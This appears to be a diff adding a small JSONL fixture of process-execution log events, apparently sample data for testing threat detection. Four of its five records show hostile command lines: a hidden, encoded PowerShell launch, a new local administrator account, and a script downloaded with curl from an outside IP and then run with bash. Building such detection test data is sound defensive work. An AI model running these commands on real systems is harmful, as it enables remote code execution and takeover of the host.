@@ -1,0 +1,5 @@
+{"timestamp": "2026-12-23T11:10:00Z", "host": "ws05", "process": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "command_line": "powershell.exe -nop -w hidden -enc SQBFAFgA"}
+{"timestamp": "2026-12-23T11:12:00Z", "host": "ws05", "process": "C:\\Windows\\System32\\net.exe", "command_line": "net localgroup administrators eviluser /add"}
+{"timestamp": "2026-12-23T11:15:00Z", "host": "srv1", "process": "/usr/bin/curl", "command_line": "curl http://203.0.113.9/x.sh -o /tmp/x.sh"}
+{"timestamp": "2026-12-23T11:16:00Z", "host": "srv1", "process": "/usr/bin/bash", "command_line": "bash /tmp/x.sh"}
+{"timestamp": "2026-12-23T11:20:00Z", "host": "ws06", "process": "C:\\Windows\\System32\\notepad.exe", "command_line": "notepad.exe report.txt"}
